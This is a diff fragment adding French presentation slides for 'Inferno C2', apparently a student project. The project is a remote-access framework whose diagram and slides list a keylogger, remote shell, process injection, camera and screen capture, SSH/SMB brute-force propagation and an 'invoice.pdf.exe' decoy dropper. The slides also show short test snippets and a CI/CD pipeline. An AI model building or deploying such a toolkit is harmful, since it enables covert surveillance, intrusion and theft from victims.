+          </tbody>
+        </table>
+      </div>
+    </div>
+
+    <!-- 3. Conteneur Schéma Mermaid Agrandie x2, Déroulable & Exportable -->
+    <div class="glass-panel p-4 border border-[rgba(0,255,65,0.35)] shadow-[0_0_20px_rgba(0,255,65,0.12)]">
+      <div class="flex items-center justify-between mb-3 border-b border-[rgba(0,255,65,0.25)] pb-2">
+        <h3 class="text-sm md:text-base font-mono text-primary font-bold flex items-center gap-2 uppercase tracking-wider">
+          <i data-lucide="git-fork" class="w-5 h-5 text-primary animate-pulse"></i> Diagramme des Flux d'Architecture (Taille x2)
+        </h3>
+        <a href="architecture_diagram.html" target="_blank" rel="noopener noreferrer" class="text-xs font-mono text-accent hover:text-white border border-[rgba(0,229,255,0.5)] px-3 py-1.5 rounded bg-[rgba(0,229,255,0.15)] shadow-[0_0_10px_rgba(0,229,255,0.2)] flex items-center gap-1.5 transition hover:scale-105 cursor-pointer">
+          <i data-lucide="external-link" class="w-4 h-4"></i> Ouvrir dans un Nouvel Onglet ↗
+        </a>
+      </div>
+      
+      <div class="w-full max-h-[480px] overflow-auto custom-scrollbar p-4 bg-[rgba(2,5,3,0.95)] border border-[rgba(0,255,65,0.3)] rounded-xl shadow-[inset_0_0_15px_rgba(0,0,0,0.8)]">
+        <div class="mermaid text-center min-w-[1300px]">
+flowchart TB
+  subgraph S["Serveur Qt6 GUI - C++17"]
+    MW["MainWindow - Interface Principale"] --> TP["TelemetryPanel - Télémétrie"]
+    MW --> KP["KeylogPanel - Keylogger"]
+    MW --> IP["IntelligencePanel - Extraction Intel"]
+    MW --> INJP["InjectionPanel - Contrôle Injection"]
+    MW --> PP["PropagationPanel - Mouvement Latéral"]
+    MW --> MP["MediaPanel - Captures et Caméra"]
+    MW --> EL["Boucle select TCP et HTTP2 nghttp2"]
+    EL --> DB["Base PostgreSQL 16 - Tables SQL"]
+  end
+  subgraph AG["Agent Client Multiplateforme - Binaire C++17"]
+    C2["C2Transport TCP / HTTP2"] --> SE["ShellExecutor - Sortie 4096B"]
+    C2 --> KL["KeyLogger Natif OS - CGEventTap / WH_KBD"]
+    C2 --> PR["ProcessProfiler - proc_listpids"]
+    C2 --> MI["Injector - macOS DYLD_INSERT et Win DLL PE"]
+    C2 --> ES["EntitlementScanner - Applications TCC"]
+    C2 --> SC["ScreenCapture et Flux Caméra - JPEG Loot"]
+    C2 --> PG["Propagator - SSH et SMB Brute-force"]
+  end
+  subgraph W["Dropper / Wrapper Leurre"]
+    W1["invoice.pdf.exe - Stub avec Icône PDF"] -->|Tier 2: Injection TCC| MI
+    W1 -->|Tier 1: Agent Autonome| SH["inferno_shim - AppData Edge dlopen"]
+    W1 --> DECOY["PDF Leurre - Ouverture Downloads"]
+  end
+  S -->|Réseau Chiffré AES-256-GCM - Protocole Malleable XOR 10B| C2
+  PG -->|Propagation Réseau Subnet| TGT["Hôtes Cibles Subnet 172.17.0.0"]
+        </div>
+      </div>
+    </div>
+
+  </div>
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 4 : ORGANISATION DU TRAVAIL & DEVOPS ═══════════ -->
+<section data-background="#020403" class="slide-architecture">
+<div class="relative z-10 max-w-5xl mx-auto">
+  
+  <div class="flex items-center justify-between mb-2">
+    <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+      <i data-lucide="git-pull-request" class="w-7 h-7 text-primary animate-pulse"></i> Organisation du Travail &amp; DevOps
+    </h2>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1 rounded bg-[rgba(0,255,65,0.08)]">
+      // DEVOPS :: CI_CD_WORKFLOW
+    </span>
+  </div>
+
+  <div class="space-y-4">
+
+    <!-- Section 1: Pipeline CI/CD Multiplateforme & CodeRabbit AI (Avec Séquence Animée) -->
+    <div class="glass-panel p-4 border border-[rgba(0,255,65,0.35)] shadow-[0_0_25px_rgba(0,255,65,0.15)]">
+      <h3 class="text-sm font-mono text-primary font-bold mb-3 flex items-center justify-between border-b border-[rgba(0,255,65,0.25)] pb-1.5 uppercase tracking-wider">
+        <span class="flex items-center gap-2">
+          <i data-lucide="play-circle" class="w-4 h-4 text-primary animate-pulse"></i> Pipeline CI/CD Multiplateforme &amp; Revue CodeRabbit AI
+        </span>
+        <span class="text-[11px] text-accent lowercase">build_and_ci.md + .coderabbit.yaml</span>
+      </h3>
+
+      <!-- Schéma Animé du Pipeline CI/CD avec Pulsation des Cartes -->
+      <div class="ci-pipeline-flow-line bg-[rgba(2,5,3,0.9)] p-3.5 rounded-xl border border-[rgba(0,255,65,0.3)] shadow-[inset_0_0_15px_rgba(0,0,0,0.8)] mb-2.5">
+        <div class="grid grid-cols-2 md:grid-cols-6 gap-2 text-center text-xs font-mono">
+          
+          <div class="ci-step-card-1 p-2 rounded bg-[rgba(0,255,65,0.1)] border border-[rgba(0,255,65,0.4)] transition">
+            <i data-lucide="git-commit" class="w-4 h-4 text-primary mx-auto mb-1"></i>
+            <div class="font-bold text-white text-[11px]">1. Git Commit</div>
+            <div class="text-[9px] text-[#88bb92] mt-0.5">Pre-commit hook</div>
+          </div>
+
+          <div class="ci-step-card-2 p-2 rounded bg-[rgba(0,229,255,0.1)] border border-[rgba(0,229,255,0.4)] transition">
+            <i data-lucide="cpu" class="w-4 h-4 text-accent mx-auto mb-1"></i>
+            <div class="font-bold text-white text-[11px]">2. Ninja Build</div>
+            <div class="text-[9px] text-[#88bb92] mt-0.5">C++17 -Werror</div>
+          </div>
+
+          <div class="ci-step-card-3 p-2 rounded bg-[rgba(255,183,0,0.1)] border border-[rgba(255,183,0,0.4)] transition">
+            <i data-lucide="check-circle-2" class="w-4 h-4 text-warn mx-auto mb-1"></i>
+            <div class="font-bold text-white text-[11px]">3. Catch2 TDD</div>
+            <div class="text-[9px] text-[#88bb92] mt-0.5">26 Suites tests</div>
+          </div>
+
+          <div class="ci-step-card-4 p-2 rounded bg-[rgba(0,229,255,0.12)] border border-[rgba(0,229,255,0.5)] transition">
+            <i data-lucide="github" class="w-4 h-4 text-accent mx-auto mb-1"></i>
+            <div class="font-bold text-white text-[11px]">4. GitHub Actions</div>
+            <div class="text-[9px] text-accent mt-0.5">Linux / Mac / Win</div>
+          </div>
+
+          <div class="ci-step-card-5 p-2 rounded bg-[rgba(255,42,42,0.12)] border border-[rgba(255,42,42,0.5)] transition">
+            <i data-lucide="bot" class="w-4 h-4 text-error mx-auto mb-1"></i>
+            <div class="font-bold text-white text-[11px]">5. CodeRabbit AI</div>
+            <div class="text-[9px] text-error mt-0.5">Automated Review</div>
+          </div>
+
+          <div class="p-2 rounded bg-[rgba(0,255,65,0.15)] border border-[rgba(0,255,65,0.5)] shadow-[0_0_10px_rgba(0,255,65,0.3)] transition">
+            <i data-lucide="package" class="w-4 h-4 text-primary mx-auto mb-1"></i>
+            <div class="font-bold text-white text-[11px]">6. Release</div>
+            <div class="text-[9px] text-primary mt-0.5">Artifacts Valides</div>
+          </div>
+
+        </div>
+      </div>
+      
+      <p class="text-xs font-mono text-[#a0cfa6] leading-relaxed">
+        <strong class="text-primary">// INTÉGRATION CONTINUE :</strong> Exécution combinée du hook pre-commit local, du workflow multiplateforme <strong class="text-accent">GitHub Actions</strong> (Ubuntu Linux, macOS Apple Clang, Windows MSVC v142) et des revues de code automatisées <strong class="text-error">CodeRabbit AI</strong> (`.coderabbit.yaml`).
+      </p>
+    </div>
+
+    <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+      
+      <!-- Section 2: Stratégie de Test TDD & Code Snippets Réels (Avec Scroll Interne) -->
+      <div class="glass-panel p-4 border border-[rgba(0,229,255,0.35)] bg-[rgba(4,12,18,0.85)] shadow-[0_0_20px_rgba(0,229,255,0.15)] flex flex-col justify-between">
+        <div>
+          <h3 class="text-sm font-mono text-accent font-bold mb-2.5 flex items-center justify-between border-b border-[rgba(0,229,255,0.25)] pb-1.5 uppercase tracking-wider">
+            <span class="flex items-center gap-2">
+              <i data-lucide="code-2" class="w-4 h-4 text-accent animate-pulse"></i> Stratégie TDD &amp; Snippets de Code (Catch2)
+            </span>
+            <span class="text-[11px] text-accent lowercase">tests/*.cpp</span>
+          </h3>
+
+          <!-- Liste des Tests avec Scroll Interne et Snippets C++ -->
+          <div class="space-y-2 max-h-[250px] overflow-auto custom-scrollbar pr-1.5">
+            
+            <div class="p-2.5 rounded bg-[rgba(2,10,6,0.9)] border border-[rgba(0,229,255,0.3)]">
+              <div class="flex items-center justify-between text-xs font-mono mb-1">
+                <span class="text-accent font-bold">1. test_malleable_protocol</span>
+                <span class="text-[10px] text-[#88bb92]">tests/malleable_packet_test.cpp</span>
+              </div>
+              <pre class="text-[10px] font-mono text-white/90 bg-[rgba(0,0,0,0.6)] p-2 rounded overflow-x-auto border border-[rgba(0,229,255,0.15)]"><code>auto res1 = CryptoContext::hmacSha256(key, data);
+auto res2 = CryptoContext::hmacSha256(key, data);
+assert(res1.size() == 32 && res1 == res2);</code></pre>
+            </div>
+
+            <div class="p-2.5 rounded bg-[rgba(2,10,6,0.9)] border border-[rgba(0,229,255,0.3)]">
+              <div class="flex items-center justify-between text-xs font-mono mb-1">
+                <span class="text-accent font-bold">2. test_luhn_validation</span>
+                <span class="text-[10px] text-[#88bb92]">tests/analysis_test.cpp</span>
+              </div>
+              <pre class="text-[10px] font-mono text-white/90 bg-[rgba(0,0,0,0.6)] p-2 rounded overflow-x-auto border border-[rgba(0,229,255,0.15)]"><code>assert(Analysis::validateLuhn("4111111111111111"));
+assert(!Analysis::validateLuhn("49927398717"));</code></pre>
+            </div>
+
+            <div class="p-2.5 rounded bg-[rgba(2,10,6,0.9)] border border-[rgba(0,229,255,0.3)]">
+              <div class="flex items-center justify-between text-xs font-mono mb-1">
+                <span class="text-accent font-bold">3. test_database_persistence</span>
+                <span class="text-[10px] text-[#88bb92]">tests/database_test.cpp</span>
+              </div>
+              <pre class="text-[10px] font-mono text-white/90 bg-[rgba(0,0,0,0.6)] p-2 rounded overflow-x-auto border border-[rgba(0,229,255,0.15)]"><code>Inferno_Database::getInstance().initPostgreSQL();
+assert(db.upsertAgent(uuid, ip, hostname, os));</code></pre>
+            </div>
+
+            <div class="p-2.5 rounded bg-[rgba(2,10,6,0.9)] border border-[rgba(0,229,255,0.3)]">
+              <div class="flex items-center justify-between text-xs font-mono mb-1">
+                <span class="text-accent font-bold">4. test_inject_e2e_macos</span>
+                <span class="text-[10px] text-[#88bb92]">tests/inject_e2e_macos_test.cpp</span>
+              </div>
+              <pre class="text-[10px] font-mono text-white/90 bg-[rgba(0,0,0,0.6)] p-2 rounded overflow-x-auto border border-[rgba(0,229,255,0.15)]"><code>setenv("DYLD_INSERT_LIBRARIES", dylibPath, 1);
+assert(MachInjector::verifyTCCPerms(appPath));</code></pre>
+            </div>
+
+          </div>
+        </div>
+
+        <div class="mt-2.5 pt-2 border-t border-[rgba(0,229,255,0.15)] flex justify-between items-center text-[11px] font-mono text-[#55775c]">
+          <span>FRAMEWORK: CATCH2 TDD</span>
+          <span class="text-accent font-bold">26 SUITES VALIDÉES</span>
+        </div>
+      </div>
+
+      <!-- Section 3: Workflow Trello & Image Capture avec Effet Zoom au Survol (Hover) -->
+      <div class="glass-panel p-4 border border-[rgba(0,255,65,0.35)] bg-[rgba(6,15,9,0.85)] shadow-[0_0_20px_rgba(0,255,65,0.15)] flex flex-col justify-between">
+        <div>
+          <h3 class="text-sm font-mono text-primary font-bold mb-2.5 flex items-center justify-between border-b border-[rgba(0,255,65,0.25)] pb-1.5 uppercase tracking-wider">
+            <span class="flex items-center gap-2">
+              <i data-lucide="kanban" class="w-4 h-4 text-primary animate-pulse"></i> Workflow Trello (Survoler pour Agrandir 🔍)
+            </span>
+            <span class="text-[11px] text-primary lowercase">trello_screen.png</span>
+          </h3>
+
+          <!-- Conteneur d'image Trello avec Zoom au Survol -->
+          <div class="trello-zoom-container mb-2.5 rounded-lg border border-[rgba(0,255,65,0.4)] shadow-[0_0_15px_rgba(0,255,65,0.2)]">
+            <img src="trello_screen.png" alt="Tableau Trello Inferno C2" class="trello-zoom-image w-full h-32 object-cover object-center">
+          </div>
+
+          <!-- 6 Colonnes Officiellement Auditives -->
+          <div class="grid grid-cols-2 gap-1.5 text-[10.5px] font-mono">
+            <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+              <span class="text-primary font-bold">1.</span> Project Vision
+            </div>
+            <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+              <span class="text-primary font-bold">2.</span> Design / Architecture
+            </div>
+            <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+              <span class="text-primary font-bold">3.</span> Sprint (Current Work)
+            </div>
+            <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+              <span class="text-primary font-bold">4.</span> Backlog
+            </div>
+            <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+              <span class="text-primary font-bold">5.</span> Code Review
+            </div>
+            <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+              <span class="text-primary font-bold">6.</span> Testing
+            </div>
+          </div>
+        </div>
+
+        <div class="mt-2.5 pt-2 border-t border-[rgba(0,255,65,0.15)] flex justify-between items-center text-[11px] font-mono text-[#55775c]">
+          <span>METHODOLOGY: KANBAN AGILE</span>
+          <span class="text-primary font-bold">6 COLONNES</span>
+        </div>
+      </div>
+
+    </div>
+
+  </div>
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 5 : LES 9 CERCLES CONCENTRIQUES D'INGÉNIERIE ═══════════ -->
+<section data-background="#020403" class="slide-circles slide-architecture">
+<div class="relative z-10 max-w-6xl mx-auto text-center">
+  
+  <div class="flex items-center justify-between mb-1 border-b border-[rgba(0,255,65,0.35)] pb-1">
+    <div>
+      <h2 class="text-xl md:text-2xl font-bold text-white tracking-tight flex items-center gap-2">
+        <i data-lucide="flame" class="w-6 h-6 text-primary animate-pulse"></i> Les 9 Cercles Concentriques d'Ingénierie
+      </h2>
+      <p class="text-[11px] font-mono text-[#a0cfa6]">Système Concentrique Emboîté (1-3 Extérieur ➔ 4-6 Moyen ➔ 7-9 Intérieur ➔ Noyau Core)</p>
+    </div>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1 rounded bg-[rgba(0,255,65,0.08)] hidden md:inline-block">
+      // RADIAL_CONCENTRIC :: ENLARGED_DISCS
+    </span>
+  </div>
+
+  <!-- Visiere Target Wheel Concentrique Agrandie (680px x 680px) -->
+  <div class="concentric-target-viewport font-mono">
+
+    <!-- Anneaux Concentriques d'Arrière-Plan -->
+    <div class="concentric-ring-outer"></div>
+    <div class="concentric-ring-middle"></div>
+    <div class="concentric-ring-inner"></div>
+
+    <!-- NOYAU CENTRAL (Inferno C2 Core) -->
+    <div class="radial-disc-node w-28 h-28 md:w-32 md:h-32 rounded-full border-2 border-primary bg-[rgba(2,6,3,0.95)] shadow-[0_0_40px_#00ff41] flex flex-col items-center justify-center text-center p-1.5" style="top: 50%; left: 50%;">
+      <i data-lucide="flame" class="w-8 h-8 text-primary animate-pulse mb-0.5"></i>
+      <div class="text-xs font-bold text-white tracking-wider">INFERNO C2</div>
+      <div class="text-[9px] text-accent font-semibold">NOYAU CORE</div>
+    </div>
+
+    <!-- 🔴 CERCLE EXTÉRIEUR : DISQUES 1, 2, 3 (Rayon = 270px) -->
+    <!-- Disc #1 : Limbes (Top 0°) -->
+    <div class="radial-disc-node circular-card-disc w-36 h-36 md:w-40 md:h-40 p-2.5 border-2 border-primary text-primary" style="top: calc(50% - 270px); left: 50%;">
+      <div class="circle-thumb mb-1 border-primary w-14 h-14 md:w-16 md:h-16">
+        <img src="circle1.png" alt="1er Cercle Limbes" class="w-full h-full object-cover">
+      </div>
+      <div class="text-[11px] font-bold text-primary">#1 LIMBES</div>
+      <div class="text-xs font-bold text-white leading-tight">Sockets select()</div>
+      <div class="text-[9.5px] text-[#a0cfa6]">POSIX / Win32</div>
+    </div>
+
+    <!-- Disc #2 : Luxure (Bottom-Right 120°) -->
+    <div class="radial-disc-node circular-card-disc w-36 h-36 md:w-40 md:h-40 p-2.5 border-2 border-accent text-accent" style="top: calc(50% + 138px); left: calc(50% + 238px);">
+      <div class="circle-thumb mb-1 border-accent w-14 h-14 md:w-16 md:h-16">
+        <img src="circle2.png" alt="2ème Cercle Luxure" class="w-full h-full object-cover">
+      </div>
+      <div class="text-[11px] font-bold text-accent">#2 LUXURE</div>
+      <div class="text-xs font-bold text-white leading-tight">Protocole RFC</div>
+      <div class="text-[9.5px] text-[#a0cfa6]">Framing XOR 10B</div>
+    </div>
+
+    <!-- Disc #3 : Gourmandise (Bottom-Left 240°) -->
+    <div class="radial-disc-node circular-card-disc w-36 h-36 md:w-40 md:h-40 p-2.5 border-2 border-warn text-warn" style="top: calc(50% + 138px); left: calc(50% - 238px);">
+      <div class="circle-thumb mb-1 border-warn w-14 h-14 md:w-16 md:h-16">
+        <img src="circle3.png" alt="3ème Cercle Gourmandise" class="w-full h-full object-cover">
+      </div>
+      <div class="text-[11px] font-bold text-warn">#3 GOURMANDISE</div>
+      <div class="text-xs font-bold text-white leading-tight">Keylogger Natif</div>
+      <div class="text-[9.5px] text-[#a0cfa6]">UUID &amp; Shell 4096B</div>
+    </div>
+
+    <!-- 🟣 CERCLE INTERMÉDIAIRE : DISQUES 4, 5, 6 (Rayon = 190px) -->
+    <!-- Disc #4 : Avarice (Top-Right 60°) -->
+    <div class="radial-disc-node circular-card-disc w-36 h-36 md:w-40 md:h-40 p-2.5 border-2 border-purple-400 text-purple-400" style="top: calc(50% - 95px); left: calc(50% + 165px);">
+      <div class="circle-thumb mb-1 border-purple-400 w-14 h-14 md:w-16 md:h-16">
+        <img src="circle4.png" alt="4ème Cercle Avarice" class="w-full h-full object-cover">
+      </div>
+      <div class="text-[11px] font-bold text-purple-400">#4 AVARICE</div>
+      <div class="text-xs font-bold text-white leading-tight">Panneau GUI Qt6</div>
+      <div class="text-[9.5px] text-[#a0cfa6]">Control Panel C2</div>
+    </div>
+
+    <!-- Disc #5 : Colère (Bottom 180°) -->
+    <div class="radial-disc-node circular-card-disc w-36 h-36 md:w-40 md:h-40 p-2.5 border-2 border-error text-error" style="top: calc(50% + 192px); left: 50%;">
+      <div class="circle-thumb mb-1 border-error w-14 h-14 md:w-16 md:h-16">
+        <img src="circle5.png" alt="5ème Cercle Colère" class="w-full h-full object-cover">
+      </div>
+      <div class="text-[11px] font-bold text-error">#5 COLÈRE</div>
+      <div class="text-xs font-bold text-white leading-tight">PostgreSQL 16</div>
+      <div class="text-[9.5px] text-[#a0cfa6]">Exfiltration BYTEA</div>
+    </div>
+
+    <!-- Disc #6 : Hérésie (Top-Left 300°) -->
+    <div class="radial-disc-node circular-card-disc w-36 h-36 md:w-40 md:h-40 p-2.5 border-2 border-primary text-primary" style="top: calc(50% - 95px); left: calc(50% - 165px);">
+      <div class="circle-thumb mb-1 border-primary w-14 h-14 md:w-16 md:h-16">
+        <img src="circle6.png" alt="6ème Cercle Hérésie" class="w-full h-full object-cover">
+      </div>
+      <div class="text-[11px] font-bold text-primary">#6 HÉRÉSIE</div>
+      <div class="text-xs font-bold text-white leading-tight">Moteur Forensic</div>
+      <div class="text-[9.5px] text-[#a0cfa6]">Algorithme de Luhn</div>
+    </div>
+
+    <!-- 🔥 CERCLE INTÉRIEUR : DISQUES 7, 8, 9 (Rayon = 105px) -->
+    <!-- Disc #7 : Violence (Top 0°) -->
+    <div class="radial-disc-node circular-card-disc w-32 h-32 md:w-36 md:h-36 p-2 border-2 border-warn text-warn" style="top: calc(50% - 105px); left: 50%;">
+      <div class="circle-thumb mb-1 border-warn w-12 h-12 md:w-14 md:h-14">
+        <img src="circle7.png" alt="7ème Cercle Violence" class="w-full h-full object-cover">
+      </div>
+      <div class="text-[10px] font-bold text-warn">#7 VIOLENCE</div>
+      <div class="text-xs font-bold text-white leading-tight">Injection OS</div>
+      <div class="text-[8.5px] text-[#a0cfa6]">macOS / Windows</div>
+    </div>
+
+    <!-- Disc #8 : Ruse (Bottom-Right 120°) -->
+    <div class="radial-disc-node circular-card-disc w-32 h-32 md:w-36 md:h-36 p-2 border-2 border-accent text-accent" style="top: calc(50% + 53px); left: calc(50% + 91px);">
+      <div class="circle-thumb mb-1 border-accent w-12 h-12 md:w-14 md:h-14">
+        <img src="circle8.png" alt="8ème Cercle Ruse" class="w-full h-full object-cover">
+      </div>
+      <div class="text-[10px] font-bold text-accent">#8 RUSE</div>
+      <div class="text-xs font-bold text-white leading-tight">Leurre PDF</div>
+      <div class="text-[8.5px] text-[#a0cfa6]">invoice.pdf.exe</div>
+    </div>
+
+    <!-- Disc #9 : Trahison (Bottom-Left 240°) -->
+    <div class="radial-disc-node circular-card-disc w-32 h-32 md:w-36 md:h-36 p-2 border-2 border-primary text-primary" style="top: calc(50% + 53px); left: calc(50% - 91px);">
+      <div class="circle-thumb mb-1 border-primary w-12 h-12 md:w-14 md:h-14">
+        <img src="circle9.png" alt="9ème Cercle Trahison" class="w-full h-full object-cover">
+      </div>
+      <div class="text-[10px] font-bold text-primary">#9 TRAHISON</div>
+      <div class="text-xs font-bold text-white leading-tight">Propagation</div>
+      <div class="text-[8.5px] text-[#a0cfa6]">SSH / SMB Brute</div>
+    </div>
+
+  </div>
+
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 6 : CERCLE 1 — LES LIMBES (SOCKET & TRANSPORT) ═══════════ -->
+<section data-background="#020403" class="slide-architecture">
+<div class="relative z-10 max-w-6xl mx-auto text-left font-mono space-y-4 max-h-[660px] overflow-y-auto custom-scrollbar pr-2">
+  
+  <!-- En-tête de Diapositive : Image Agrandie & Visible à côté du Titre -->
+  <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.35)] pb-2.5 gap-4">
+    <div class="flex items-center gap-4">
+      <!-- Vignette d'image VRAIMENT GRANDE et bien visible (112px / 128px) -->
+      <div class="w-28 h-28 md:w-32 md:h-32 rounded-full border-2 border-primary overflow-hidden shrink-0 shadow-[0_0_40px_#00ff41]">
+        <img src="circle1.png" alt="1er Cercle Les Limbes" class="w-full h-full object-cover">
+      </div>
+      <div>
+        <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+          <i data-lucide="network" class="w-7 h-7 text-primary animate-pulse"></i> 1er Cercle — Les Limbes (Sockets Async &amp; Transport)
+        </h2>
+        <p class="text-xs md:text-sm font-mono text-[#a0cfa6]">Architecture Réseau de Base Dante's Inferno (Basé sur <span class="text-accent">AUDIT_CYCLES.md</span>)</p>
+      </div>
+    </div>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1.5 rounded bg-[rgba(0,255,65,0.08)] hidden md:inline-block">
+      // CIRCLE_1 :: LIMBO_SOCKET_RAII
+    </span>
+  </div>
+
+  <!-- 1. TOUTE PREMIÈRE PLACE (TOP) : OBJECTIF CENTRAL DU CERCLE 1 (CARD GÉANTE & GRAND TEXTE) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,229,255,0.5)] bg-[rgba(2,14,20,0.95)] rounded-2xl shadow-[0_0_30px_rgba(0,229,255,0.25)]">
+    <h3 class="text-base md:text-lg font-bold text-accent mb-2 flex items-center gap-2 uppercase tracking-wider border-b border-[rgba(0,229,255,0.3)] pb-1.5">
+      <i data-lucide="target" class="w-5 h-5 text-accent animate-pulse"></i> Objectif Central du Cercle 1
+    </h3>
+    <p class="text-sm md:text-base text-[#c6f6cb] leading-relaxed font-sans font-medium">
+      Encapsuler l'ensemble des syscalls réseau POSIX (<code class="text-primary font-mono">socket</code>, <code class="text-primary font-mono">connect</code>, <code class="text-primary font-mono">select</code>) et Winsock (<code class="text-accent font-mono">SOCKET</code>) au sein d'une classe <code class="text-primary font-mono font-bold">Socket.cpp</code> C++17 à gestion de mémoire <strong class="text-white">RAII stricte</strong>, sans aucun <code class="text-warn font-mono">thread/fork</code> sur le multiplexage non-bloquant.
+    </p>
+  </div>
+
+  <!-- 2. DEUXIÈME PLACE : HERO SCHÉMA DE MULTIPLEXAGE SELECT() (GRAND & LISIBLE) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,255,65,0.5)] bg-[rgba(2,10,5,0.95)] rounded-2xl shadow-[0_0_35px_rgba(0,255,65,0.25)]">
+    <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center gap-2 uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+      <i data-lucide="cpu" class="w-5 h-5 text-primary animate-pulse"></i> Schéma de Fonctionnement Réseau : Multiplexage Non-Bloquant select()
+    </h3>
+    
+    <!-- Étape par Étape du Schéma Réseau avec Grand Texte Lisible -->
+    <div class="grid grid-cols-1 md:grid-cols-3 gap-3.5 text-center font-mono mt-3">
+      
+      <div class="p-3.5 rounded-xl bg-[rgba(0,255,65,0.12)] border-2 border-[rgba(0,255,65,0.45)] shadow-[0_0_15px_rgba(0,255,65,0.2)]">
+        <i data-lucide="users" class="w-6 h-6 text-primary mx-auto mb-1.5"></i>
+        <div class="font-bold text-white text-xs md:text-sm mb-1">1. Connexions Clients Multiples</div>
+        <p class="text-[11px] text-[#b0e2b6] leading-tight">
+          Agents macOS, Windows &amp; Linux connectés en simultané sur le port TCP <code class="text-primary font-bold">fd</code> non-bloquant.
+        </p>
+      </div>
+
+      <div class="p-3.5 rounded-xl bg-[rgba(0,229,255,0.12)] border-2 border-[rgba(0,229,255,0.45)] shadow-[0_0_15px_rgba(0,229,255,0.2)]">
+        <i data-lucide="refresh-cw" class="w-6 h-6 text-accent mx-auto mb-1.5 animate-spin"></i>
+        <div class="font-bold text-accent text-xs md:text-sm mb-1">2. Worker Event Loop select()</div>
+        <p class="text-[11px] text-[#a0e2f5] leading-tight">
+          Boucle d'écoute <code class="text-accent font-bold">select(max_fd + 1, &amp;read_fds)</code> surveillant les sockets sans aucun thread ni fork.
+        </p>
+      </div>
+
+      <div class="p-3.5 rounded-xl bg-[rgba(255,183,0,0.12)] border-2 border-[rgba(255,183,0,0.45)] shadow-[0_0_15px_rgba(255,183,0,0.2)]">
+        <i data-lucide="shield-check" class="w-6 h-6 text-warn mx-auto mb-1.5"></i>
+        <div class="font-bold text-warn text-xs md:text-sm mb-1">3. Dispatch &amp; Session HMAC</div>
+        <p class="text-[11px] text-[#f5e6a0] leading-tight">
+          Transmission vers <code class="text-warn font-bold">C2Transport</code> avec dérivation de clé HMAC-SHA256 &amp; chiffrement AES-GCM.
+        </p>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- 3. TROISIÈME PLACE : CARD LISTE DES ÉLÉMENTS LIVRÉS (GRANDE & EN POSITION CENTRALE) -->
+  <div class="max-w-5xl mx-auto w-full">
+    <div class="glass-panel p-4 border-2 border-[rgba(0,255,65,0.45)] bg-[rgba(4,14,8,0.95)] rounded-2xl shadow-[0_0_25px_rgba(0,255,65,0.2)]">
+      <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+        <span><i data-lucide="package-check" class="w-5 h-5 text-primary inline mr-1.5"></i> 5 Éléments Livrés de l'Architecture Réseau (~500 LOC)</span>
+        <span class="text-xs md:text-sm text-accent font-bold">100% CONFORME ✓</span>
+      </h3>
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-2.5 text-xs md:text-sm text-white/95">
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-primary font-bold">Socket.cpp</code> : RAII POSIX &amp; Winsock2 (zero memory leak)</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,229,255,0.06)] border border-[rgba(0,229,255,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-accent shrink-0"></i> <span><code class="text-accent font-bold">ITransport</code> : Interface abstraite TCP &amp; HTTP/2</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(255,183,0,0.06)] border border-[rgba(255,183,0,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-warn shrink-0"></i> <span><code class="text-warn font-bold">C2Transport</code> : Handshake greeting 64B &amp; HMAC session key</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(168,85,247,0.06)] border border-[rgba(168,85,247,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-purple-400 shrink-0"></i> <span><code class="text-purple-400 font-bold">CryptoContext</code> : Engine AES-256-GCM Singleton</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)] col-span-1 md:col-span-2"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-[#a0cfa6] font-bold">TCP KeepAlive</code> : Sondes automatiques configurables 30s idle / 10s interval</span></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 4. QUATRIÈME PLACE : SNIPPETS COMPACTS (Gauche) + PREUVES DE TESTS (Droite) -->
+  <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+    
+    <!-- Code Snippets Complete & Compacts avec Scroll Interne -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,229,255,0.35)] bg-[rgba(2,10,16,0.9)] rounded-xl">
